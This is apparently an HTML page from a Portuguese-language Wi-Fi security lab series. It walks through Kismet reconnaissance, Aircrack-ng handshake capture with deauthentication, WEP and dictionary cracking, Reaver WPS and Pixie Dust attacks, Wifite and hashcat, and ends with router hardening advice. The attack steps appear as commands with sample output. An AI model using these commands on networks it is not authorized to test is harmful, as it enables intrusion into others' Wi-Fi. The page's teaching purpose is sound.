@@ -1,0 +1,436 @@
+<section id="setup">
+<h2>1. Configuração do ambiente</h2>
+<p>
+      O laboratório utiliza <strong>Kali Linux ou Parrot OS Security</strong>, ambientes amplamente usados em auditoria de segurança e forense digital. Em ambos os casos, valide a disponibilidade das ferramentas e mantenha o sistema atualizado.
+      O adaptador wireless USB deve suportar <strong>Monitor Mode</strong> e <strong>Packet Injection</strong>
+      - requisitos obrigatórios para captura ativa e passiva.
+    </p>
+
+    <h3>Hardware recomendado</h3>
+    <div class="table-wrap">
+      <table>
+        <tr><th>Componente</th><th>Recomendação</th><th>Observação</th></tr>
+        <tr><td>Distribuição Linux</td><td><a href="https://www.kali.org/" target="_blank" rel="noreferrer">Kali Linux</a> • <a href="https://parrotsec.org/" target="_blank" rel="noreferrer">Parrot OS Security</a></td><td>Use sempre ambiente controlado, atualizado e autorizado.</td></tr>
+        <tr><td>RTL8812AU - Realtek</td><td>ALFA AWUS036ACH</td><td>Dual-band 2.4 GHz / 5 GHz; muito usado em auditorias pela estabilidade em modo monitor e injeção de pacotes.</td></tr>
+        <tr><td>MT7612U - MediaTek</td><td>ALFA AWUS036ACM ou Comfast CF-WU785AC</td><td>Boa compatibilidade nativa em kernels Linux recentes; opção moderna e estável.</td></tr>
+        <tr><td>AR9271 - Atheros</td><td>TP-Link TL-WN722N versão 1 ou adaptadores genéricos AR9271</td><td>Chipset clássico e muito estável; limitado à banda de 2.4 GHz.</td></tr>
+        <tr><td>RT3070 - Ralink</td><td>ALFA AWUS036NH ou compatíveis</td><td>Opção clássica 2.4 GHz, geralmente plug-and-play em várias distribuições Linux.</td></tr>
+      </table>
+    </div>
+
+
+
+    <h3>Access point de baixo custo e clientes legítimos</h3>
+    <p>
+      Para simular conexões reais de usuários, utilize um roteador doméstico configurado como <strong>access point isolado</strong>, sem conexão com redes institucionais ou de terceiros.
+      A recomendação de baixo custo para laboratório é um equipamento <strong>dual-band AC1200</strong>, pois permite testar cenários em 2.4 GHz e 5 GHz com WPA2/WPA3 quando disponível.
+    </p>
+    <div class="table-wrap">
+      <table>
+        <tr><th>Item</th><th>Recomendação</th><th>Uso no laboratório</th></tr>
+        <tr><td>Access point de baixo custo</td><td>Mercusys MR30G AC1200 ou TP-Link Archer C6/AC1200</td><td>Criar SSID de laboratório, testar 2.4 GHz e 5 GHz, validar WPA2/WPA3 quando disponível e manter o ambiente isolado.</td></tr>
+        <tr><td>Cliente legítimo 1</td><td>Smartphone Android ou iPhone</td><td>Simular usuário móvel conectado ao SSID do laboratório, gerar tráfego comum e observar associação, sinal e roaming.</td></tr>
+        <tr><td>Cliente legítimo 2</td><td>Notebook Windows, Linux ou macOS</td><td>Simular usuário corporativo, executar navegação controlada, ping para o gateway e transferência de arquivo local.</td></tr>
+        <tr><td>Configuração inicial sugerida</td><td>SSID: Lab-WiFi-Seguro; WPA2-AES ou WPA3-Personal; senha forte; rede sem dados reais</td><td>Ambiente educacional reproduzível, seguro e adequado para observação defensiva e testes autorizados.</td></tr>
+      </table>
+    </div>
+    <div class="aviso" style="margin-top:1rem">
+      Para preservar a segurança do laboratório, use um access point dedicado, com SSID próprio, senha exclusiva e sem equipamentos pessoais sensíveis conectados.
+      Smartphones e notebooks devem atuar apenas como <strong>clientes legítimos de teste</strong>, gerando tráfego benigno para análise.
+    </div>
+
+
+        <h3>Verificar suporte a monitor mode</h3>
+    <pre><code><span class="cm"># Listar modos suportados pelo adaptador</span>
+iw list | grep -A 10 "Supported interface modes"
+
+<span class="cs">Supported interface modes:
+ * managed
+ * AP
+ * monitor          ← obrigatório para captura passiva
+ * P2P-client</span></code></pre>
+
+    <h3>Instalar ferramentas</h3>
+    <pre><code>apt update && apt install -y kismet aircrack-ng reaver wifite hcxtools hashcat
+
+<span class="cs">✓ kismet instalado
+✓ aircrack-ng instalado
+✓ reaver instalado
+✓ wifite instalado
+✓ hcxtools instalado   <span class="cm"># conversão de hashes para hashcat</span>
+✓ hashcat instalado    <span class="cm"># cracking acelerado por GPU</span></span></code></pre>
+
+    <h3>Identificar a interface wireless</h3>
+    <pre><code>ip link show | grep -i wlan
+<span class="cs">3: wlan0: &lt;BROADCAST,MULTICAST&gt; mtu 1500 state DOWN</span>
+
+iwconfig wlan0
+<span class="cs">wlan0   IEEE 802.11  ESSID:off/any
+        Mode:Managed  Frequency:2.412 GHz  Tx-Power=20 dBm</span></code></pre>
+
+    <div class="badge-row" style="margin-top:1rem">
+      <span class="badge badge-gray">root obrigatório</span>
+      <span class="badge badge-blue">chipsets RTL8812AU · MT7612U · AR9271 · RT3070</span>
+      <span class="badge badge-red">somente rede própria ou autorizada</span>
+    </div>
+</section>
+
+<section id="kismet">
+<h2>2. Kismet - reconhecimento passivo</h2>
+<p>
+      Kismet é um sniffer e IDS wireless que opera em modo <strong>exclusivamente passivo</strong>:
+      não transmite pacotes, apenas captura o tráfego presente no ar. Por isso, é ideal para
+      mapeamento de redes sem ser detectado por sistemas de monitoramento.
+    </p>
+
+    <h3>Iniciar o Kismet</h3>
+    <pre><code><span class="cm"># Iniciar com interface wlan0</span>
+kismet -c wlan0
+
+<span class="cs">[INFO] Launched kismet server
+[INFO] Web UI disponível → http://localhost:2501
+[INFO] Capturando em wlan0
+
+[FOUND] AP: HomeNet_5G    BSSID: AA:BB:CC:11:22:33  Ch:6   WPA2  -62dBm
+[FOUND] AP: LabRouter     BSSID: AA:BB:CC:44:55:66  Ch:36  WPA3  -55dBm</span>
+<span class="cw">[WARN]  AP: OLD_NETWORK   BSSID: AA:BB:CC:77:88:99  Ch:1   WEP   -78dBm ← VULNERÁVEL</span></code></pre>
+
+    <h3>Exportar dados para análise</h3>
+    <pre><code><span class="cm"># Converter captura Kismet para PCAP (análise no Wireshark)</span>
+kismetdb_to_wireshark --in kismet.kismet --out captura.pcap
+
+<span class="cs">✓ captura.pcap exportado (1.2 MB, 4832 frames)
+✓ redes.csv exportado (23 APs, 47 clientes)</span></code></pre>
+
+    <h3>Identificar probe requests</h3>
+    <p>
+      Dispositivos sem fio transmitem <em>probe requests</em> buscando redes salvas anteriormente.
+      Esse tráfego revela histórico de conexões do usuário e pode ser explorado em ataques de
+      engenharia social ou rogue AP.
+    </p>
+    <pre><code><span class="cm"># Listar dispositivos e as redes que estão buscando</span>
+grep "probe" kismet.log | awk '{print $5, $8}'
+
+<span class="cs">Device AA:11:22:33:44:55  →  "CasaAntiga_WiFi"
+Device BB:66:77:88:99:00  →  "HotelABC_Guest"</span></code></pre>
+
+    <h3>Kismet como IDS na própria rede</h3>
+    <pre><code><span class="cm"># Alertar sobre flood de desautenticação e rogue APs</span>
+kismet -c wlan0 --alert DEAUTHFLOOD,5,1 --alert APSPOOF,10,60
+
+<span class="cw">[ALERT] DEAUTHFLOOD: possível ataque de desautenticação detectado!
+        Origem: AA:BB:CC:11:22:33 → 5 frames em 1 segundo</span></code></pre>
+
+    <div class="badge-row" style="margin-top:1rem">
+      <span class="badge badge-green">passivo - stealth total</span>
+      <span class="badge badge-blue">detecta WEP / WPA / WPA2 / WPA3</span>
+      <span class="badge badge-blue">mapeia clientes e APs</span>
+    </div>
+</section>
+
+<section id="aircrack">
+<h2>3. Aircrack-ng - captura e análise</h2>
+<p>
+      O conjunto Aircrack-ng é a suite mais completa para auditoria de redes Wi-Fi.
+      Cada ferramenta da suite cobre uma etapa do processo de análise.
+    </p>
+
+    <div class="flow">
+      <div class="flow-step">airmon-ng</div><div class="flow-arr">→</div>
+      <div class="flow-step">airodump-ng</div><div class="flow-arr">→</div>
+      <div class="flow-step">aireplay-ng</div><div class="flow-arr">→</div>
+      <div class="flow-step">aircrack-ng</div>
+    </div>
+
+    <div class="table-wrap">
+      <table>
+        <tr><th>Ferramenta</th><th>Função</th></tr>
+        <tr><td><code>airmon-ng</code></td><td>Ativar e gerenciar o modo monitor na interface</td></tr>
+        <tr><td><code>airodump-ng</code></td><td>Capturar pacotes e listar redes e clientes</td></tr>
+        <tr><td><code>aireplay-ng</code></td><td>Injetar pacotes (DeAuth, ARP replay etc.)</td></tr>
+        <tr><td><code>aircrack-ng</code></td><td>Analisar capturas e tentar recuperar a chave</td></tr>
+      </table>
+    </div>
+
+    <h3>Passo 1 - ativar monitor mode</h3>
+    <pre><code><span class="cm"># Encerrar processos que conflitam com o monitor mode</span>
+airmon-ng check kill
+
+<span class="cm"># Ativar monitor mode na interface wlan0</span>
+airmon-ng start wlan0
+
+<span class="cs">✓ Processos encerrados: NetworkManager, wpa_supplicant
+✓ Interface de monitor criada: wlan0mon</span></code></pre>
+
+    <h3>Passo 2 - escanear redes</h3>
+    <pre><code><span class="cm"># Escanear bandas 2.4 GHz e 5 GHz e salvar captura</span>
+airodump-ng wlan0mon --band abg -w captura --output-format pcap
+
+<span class="cm"> BSSID              CH  PWR  ENC    ESSID</span>
+<span class="cs"> AA:BB:CC:11:22:33   6  -62  WPA2   TargetNetwork
+ AA:BB:CC:44:55:66  36  -55  WPA3   LabRouter</span>
+<span class="cw"> AA:BB:CC:77:88:99   1  -78  WEP    OldRouter     ← crack em minutos</span></code></pre>
+
+    <h3>Passo 3 - capturar handshake WPA2</h3>
+    <pre><code><span class="cm"># Focar em canal e BSSID do alvo</span>
+airodump-ng -c 6 --bssid AA:BB:CC:11:22:33 -w handshake wlan0mon
+
+<span class="cm"># Em outro terminal: desautenticar cliente para forçar reconexão</span>
+aireplay-ng -0 5 -a AA:BB:CC:11:22:33 -c DD:EE:FF:00:11:22 wlan0mon
+
+<span class="cw">Enviando 5 frames de DeAuth direcionados...</span>
+<span class="cs">WPA handshake: AA:BB:CC:11:22:33  ← capturado com sucesso</span></code></pre>
+
+    <h3>Passo 4 - tentativa de recuperação da chave por dicionário</h3>
+    <pre><code><span class="cm"># Testar senhas do wordlist rockyou contra o handshake capturado</span>
+aircrack-ng -w /usr/share/wordlists/rockyou.txt handshake-01.cap
+
+<span class="cm">Testando 14.341.564 chaves...</span>
+<span class="cs">KEY FOUND! [ senha123 ]
+Tempo decorrido: 4m 23s  |  Velocidade: 54.521 chaves/s</span></code></pre>
+
+    <h3>WEP - crack direto (protocolo obsoleto)</h3>
+    <pre><code><span class="cm"># Coletar IVs via ataque de reinjeção ARP</span>
+aireplay-ng -3 -b AA:BB:CC:77:88:99 wlan0mon
+
+<span class="cm"># Iniciar crack quando houver IVs suficientes (~50.000)</span>
+aircrack-ng -b AA:BB:CC:77:88:99 captura-01.cap
+
+<span class="cs">KEY FOUND! [ 1A:2B:3C:4D:5E ]</span>
+<span class="cm"># WEP é quebrado em minutos - nunca utilize este protocolo</span></code></pre>
+
+    <h3>Restaurar interface ao modo gerenciado</h3>
+    <pre><code>airmon-ng stop wlan0mon && service NetworkManager restart</code></pre>
+</section>
+
+<section id="reaver">
+<h2>4. Reaver - ataque ao WPS PIN</h2>
+<p>
+      O WPS (Wi-Fi Protected Setup) possui uma vulnerabilidade de design documentada: o PIN de
+      8 dígitos é verificado em duas metades independentes, reduzindo o espaço de busca de
+      100 milhões de combinações para apenas <strong>cerca de 11.000 tentativas</strong>.
+      Roteadores com WPS ativo são, portanto, suscetíveis a ataques de força bruta.
+    </p>
+
+    <h3>Passo 1 - verificar roteadores com WPS ativo</h3>
+    <pre><code><span class="cm"># Listar APs com WPS e status de bloqueio</span>
+wash -i wlan0mon --ignore-fcs
+
+<span class="cm"> BSSID              Ch  dBm  WPS  Lck  ESSID</span>
+<span class="cs"> AA:BB:CC:11:22:33   6  -62  2.0  No   TargetRouter   ← WPS ativo e desbloqueado</span>
+<span class="cw"> AA:BB:CC:44:55:66  36  -55  2.0  Yes  LabRouter      ← WPS bloqueado após tentativas</span></code></pre>
+
+    <h3>Passo 2 - brute-force do PIN WPS</h3>
+    <pre><code><span class="cm"># -vv = verbose | --delay = pausa entre tentativas para evitar lockout</span>
+reaver -i wlan0mon -b AA:BB:CC:11:22:33 -vv --delay 1 --no-associate
+
+<span class="cs">[+] Tentando PIN 12345670
+[+] Tentando PIN 00005678</span>
+<span class="cw">[!] Rate limiting detectado - aumentando delay para 5s...</span>
+<span class="cs">[+] WPS PIN: '87654321'
+[+] WPA PSK: 'MinhaRedeFibra2024'</span></code></pre>
+
+    <h3>Passo 3 - Pixie Dust attack (ataque offline, muito mais rápido)</h3>
+    <p>
+      O ataque Pixie Dust explora a geração fraca de nonces aleatórios em chips vulneráveis
+      (Ralink, Broadcom, Realtek antigos). Em vez de testar PINs sequencialmente, a chave é
+      derivada offline a partir de dois nonces capturados em uma única troca de mensagens WPS.
+    </p>
+    <pre><code><span class="cm"># -K 1 = habilitar Pixie Dust attack</span>
+reaver -i wlan0mon -b AA:BB:CC:11:22:33 -vv -K 1
+
+<span class="cs">[Pixie-Dust] Nonces capturados. Calculando chave offline...
+[Pixie-Dust] WPS PIN recuperado em 43 segundos!</span></code></pre>
+
+    <h3>Comparativo dos métodos</h3>
+    <div class="table-wrap">
+      <table>
+        <tr><th>Método</th><th>Tempo estimado</th><th>Requisito</th></tr>
+        <tr><td>Brute-force PIN</td><td>2-10 horas</td><td>WPS ativo, sem lockout</td></tr>
+        <tr><td>Pixie Dust</td><td>Segundos a minutos</td><td>Chip vulnerável (Ralink, Broadcom antigo)</td></tr>
+      </table>
+    </div>
+
+    <div class="aviso" style="margin-top:1rem">
+      Roteadores modernos implementam <strong>lockout automático</strong> após 3 a 5 tentativas falhas consecutivas,
+      tornando o brute-force inviável na prática. A contramedida mais eficaz é desabilitar o WPS completamente.
+    </div>
+</section>
+
+<section id="wifite">
+<h2>5. Wifite - automação completa</h2>
+<p>
+      Wifite orquestra automaticamente as ferramentas da suite Aircrack-ng e o Reaver,
+      selecionando o vetor de ataque mais adequado para cada rede identificada.
+      Reduz a necessidade de executar comandos individuais em sequência durante uma auditoria.
+    </p>
+
+    <h3>Uso básico</h3>
+    <pre><code><span class="cm"># Escanear, selecionar alvos e atacar automaticamente</span>
+wifite --wpa --wps --dict /usr/share/wordlists/rockyou.txt
+
+<span class="cs"> [+] Escaneando alvos... (CTRL+C para parar e listar)</span>
+
+<span class="cm">   NUM  ESSID           BSSID              CH  ENC   WPS  CLIENTES</span>
+<span class="cs">     1  TargetNet       AA:BB:CC:11:22:33   6  WPA2  Sim  3
+     2  OldRouter       AA:BB:CC:77:88:99   1  WEP   Não  1</span>
+
+<span class="cw"> [!] Atacando #1 TargetNet (WPA2 + WPS)</span>
+<span class="cs"> [+] Pixie-Dust concluído em 1m 12s
+ [+] Resultado → PSK: senha123</span></code></pre>
+
+    <h3>Opções de filtragem</h3>
+    <pre><code><span class="cm"># Apenas redes com sinal forte, sem enviar frames de desautenticação</span>
+wifite --wpa --min-power -60 --nodeauth
+
+<span class="cm"># Somente ataque WPS, ignorar handshake WPA</span>
+wifite --wps --no-wpa
+
+<span class="cm"># Capturar PMKID (não exige cliente associado)</span>
+wifite --pmkid</code></pre>
+
+    <h3>Pós-captura com Hashcat (aceleração por GPU)</h3>
+    <p>
+      Para aumentar significativamente a velocidade de recuperação de senhas, é possível converter
+      a captura para o formato nativo do Hashcat e utilizar a GPU da máquina de testes.
+    </p>
+    <pre><code><span class="cm"># Converter handshake .cap para formato Hashcat (hc22000)</span>
+hcxtools -i handshake.pcap -o hash.hc22000
+
+<span class="cm"># Executar crack com regras de mutação de senha</span>
+hashcat -m 22000 hash.hc22000 rockyou.txt --rules-file best64.rule
+
+<span class="cs">Session: hashcat  STATUS: Cracked
+Hash: $PMKID$...:MinhaRede:senhaForte99
+Velocidade: 2.1 MH/s  (RTX 3080)</span></code></pre>
+
+    <h3>Comparativo de velocidade</h3>
+    <div class="table-wrap">
+      <table>
+        <tr><th>Método</th><th>Velocidade aproximada</th><th>Observação</th></tr>
+        <tr><td>aircrack-ng (CPU)</td><td>50-200 mil chaves/s</td><td>Depende do processador</td></tr>
+        <tr><td>hashcat (GPU mid-range)</td><td>500 mil - 2 M chaves/s</td><td>RTX 3060 ou superior</td></tr>
+        <tr><td>hashcat (GPU high-end)</td><td>2-5 M chaves/s</td><td>RTX 3080/4080</td></tr>
+      </table>
+    </div>
+
+    <div class="badge-row" style="margin-top:1rem">
+      <span class="badge badge-blue">orquestra aircrack-ng + reaver</span>
+      <span class="badge badge-green">ideal para auditorias completas</span>
+      <span class="badge badge-orange">requer root e monitor mode</span>
+    </div>
+</section>
+
+<section id="defesa">
+<h2>6. Hardening e defesa</h2>
+<p>
+      O conhecimento das técnicas de ataque é essencial para implementar contramedidas eficazes.
+      A seguir, um checklist de configurações que eliminam ou mitigam os vetores abordados neste laboratório.
+    </p>
+
+    <h3>Checklist de segurança para roteadores</h3>
+    <ul class="check">
+      <li><span class="ok">✓</span><span>Usar <strong>WPA3</strong> sempre que possível. Mínimo aceitável: WPA2-AES (CCMP). Nunca usar TKIP ou WEP.</span></li>
+      <li><span class="ok">✓</span><span><strong>Desabilitar WPS</strong> completamente no painel de administração do roteador.</span></li>
+      <li><span class="ok">✓</span><span>Senha Wi-Fi com <strong>16 ou mais caracteres</strong>, gerada aleatoriamente, com letras, números e símbolos.</span></li>
+      <li><span class="ok">✓</span><span>Habilitar <strong>PMF</strong> (Protected Management Frames / IEEE 802.11w) para proteção contra ataques de desautenticação.</span></li>
+      <li><span class="ok">✓</span><span>Criar <strong>rede isolada para dispositivos IoT</strong> via VLAN ou rede de convidados sem acesso à rede principal.</span></li>
+      <li><span class="ok">✓</span><span><strong>Atualizar o firmware</strong> do roteador regularmente para corrigir vulnerabilidades conhecidas.</span></li>
+      <li><span class="ok">✓</span><span>Monitorar a própria rede com Kismet configurado como <strong>IDS</strong> para detectar ataques e rogue APs.</span></li>
+      <li><span class="nao">✗</span><span>Evitar senhas baseadas em nome da rede, endereço residencial, data ou nome de pessoa.</span></li>
+      <li><span class="nao">✗</span><span>Evitar acumular redes salvas no dispositivo - probe requests revelam histórico de conexões.</span></li>
+      <li><span class="nao">✗</span><span>Não manter redes abertas sem autenticação em ambientes com dados sensíveis.</span></li>
+    </ul>
+
+    <h3>Gerar senha forte via linha de comando</h3>
+    <pre><code><span class="cm"># Gerar 24 bytes aleatórios em base64</span>
+openssl rand -base64 24
+<span class="cs">K9mXpQ2vRw7nLsYdFhJcUbE4==   ← use como senha Wi-Fi</span>
+
+<span class="cm"># Alternativa: caracteres alfanuméricos e símbolos</span>
+tr -dc 'A-Za-z0-9!@#$%' &lt; /dev/urandom | head -c 20; echo
+<span class="cs">mK8!xR2@qP5#wL9$vN3%</span></code></pre>
+
+    <h3>Verificar se a senha foi exposta em vazamentos</h3>
+    <pre><code><span class="cm"># Calcular SHA-1 da senha localmente</span>
+echo -n "SuaSenha123" | sha1sum | cut -c1-5
+<span class="cs">A94A8   ← consulte os 5 primeiros caracteres em haveibeenpwned.com/passwords</span>
+<span class="cm"># O método k-anonymity garante que a senha completa nunca sai do seu sistema</span></code></pre>
+
+    <h3>Comparativo de protocolos de segurança Wi-Fi</h3>
+    <div class="table-wrap">
+      <table>
+        <tr><th>Protocolo</th><th>Ano</th><th>Criptografia</th><th>Situação</th></tr>
+        <tr><td>WEP</td><td>1997</td><td>RC4 (quebrado)</td><td><strong style="color:#b3261e">Obsoleto - nunca use</strong></td></tr>
+        <tr><td>WPA</td><td>2003</td><td>TKIP (fraco)</td><td><strong style="color:#b3261e">Obsoleto - nunca use</strong></td></tr>
+        <tr><td>WPA2-TKIP</td><td>2004</td><td>TKIP (fraco)</td><td><strong style="color:#b3261e">Evitar</strong></td></tr>
+        <tr><td>WPA2-AES</td><td>2004</td><td>AES-CCMP 128 bits</td><td><strong style="color:#5b6776">Aceitável</strong></td></tr>
+        <tr><td>WPA3-Personal</td><td>2018</td><td>AES-CCMP 128 bits + SAE</td><td><strong style="color:#5b6776">Recomendado</strong></td></tr>
+        <tr><td>WPA3-Enterprise</td><td>2018</td><td>AES-GCMP 256 bits</td><td><strong style="color:#0b6e80">Máxima segurança</strong></td></tr>
+      </table>
+    </div>
+
+    <h3>Referências e próximos passos</h3>
+    <div class="link-grid">
+      <div class="link-card">
+        <div class="lc-label">Certificação</div>
+        <div class="lc-title">CEH - EC-Council</div>
+        <div class="lc-desc">Certified Ethical Hacker. Cobre extensivamente pentest Wi-Fi.</div>
+        <a class="lc-link" href="https://www.eccouncil.org/train-certify/certified-ethical-hacker-ceh/" target="_blank">ec-council.org ↗</a>
+      </div>
+      <div class="link-card">
+        <div class="lc-label">Certificação</div>
+        <div class="lc-title">eJPT - eLearnSecurity</div>
+        <div class="lc-desc">Entry-level. Inclui módulo de segurança wireless.</div>
+        <a class="lc-link" href="https://ine.com/learning/certifications/internal/elearnsecurity-junior-penetration-tester-cert" target="_blank">ine.com ↗</a>
+      </div>
+      <div class="link-card">
+        <div class="lc-label">Prática</div>
+        <div class="lc-title">TryHackMe</div>
+        <div class="lc-desc">Sala "WiFi Hacking" com ambiente controlado e guiado.</div>
+        <a class="lc-link" href="https://tryhackme.com" target="_blank">tryhackme.com ↗</a>
+      </div>
+      <div class="link-card">
+        <div class="lc-label">Documentação</div>
+        <div class="lc-title">Aircrack-ng Wiki</div>
+        <div class="lc-desc">Referência oficial da suite com tutoriais e compatibilidade.</div>
+        <a class="lc-link" href="https://www.aircrack-ng.org/documentation.html" target="_blank">aircrack-ng.org ↗</a>
+      </div>
+      <div class="link-card">
+        <div class="lc-label">Distribuição</div>
+        <div class="lc-title">Kali Linux</div>
+        <div class="lc-desc">Distribuição Debian voltada a testes de segurança, pesquisa, forense e auditorias autorizadas.</div>
+        <a class="lc-link" href="https://www.kali.org/" target="_blank" rel="noreferrer">kali.org ↗</a>
+      </div>
+      <div class="link-card">
+        <div class="lc-label">Distribuição</div>
+        <div class="lc-title">Parrot OS Security</div>
+        <div class="lc-desc">Plataforma de segurança para pentest, forense digital, engenharia reversa e pesquisa.</div>
+        <a class="lc-link" href="https://parrotsec.org/" target="_blank" rel="noreferrer">parrotsec.org ↗</a>
+      </div>
+      <div class="link-card">
+        <div class="lc-label">Access point</div>
+        <div class="lc-title">Mercusys MR30G AC1200</div>
+        <div class="lc-desc">Roteador dual-band AC1200 com portas Gigabit, MU-MIMO e modo Access Point, adequado para laboratório isolado.</div>
+        <a class="lc-link" href="https://www.mercusys.com.br/product/wifi-router/mr30g/v1.2/" target="_blank" rel="noreferrer">mercusys.com.br ↗</a>
+      </div>
+      <div class="link-card">
+        <div class="lc-label">Access point</div>
+        <div class="lc-title">TP-Link Archer C6</div>
+        <div class="lc-desc">Roteador dual-band 802.11ac/AC1200-AC1300, com suporte a 2.4 GHz e 5 GHz, útil para cenários de laboratório.</div>
+        <a class="lc-link" href="https://www.tp-link.com/br/home-networking/wifi-router/archer-c6/" target="_blank" rel="noreferrer">tp-link.com ↗</a>
+      </div>
+      <div class="link-card">
+        <div class="lc-label">Lab Anterior</div>
+        <div class="lc-title">Lab 04 - Ataques e Contramedidas</div>
+        <div class="lc-desc">DeAuth, Evil Twin, WPS e contramedidas práticas no ambiente isolado.</div>
+        <a class="lc-link" href="lab04-ataques.html">← Voltar</a>
+      </div>
+      <div class="link-card">
+        <div class="lc-label">Índice</div>
+        <div class="lc-title">Todos os laboratórios</div>
+        <div class="lc-desc">Retornar à página inicial com todos os 5 laboratórios da série.</div>
+        <a class="lc-link" href="index.html">← Índice</a>
+      </div>
+    </div>
+</section>
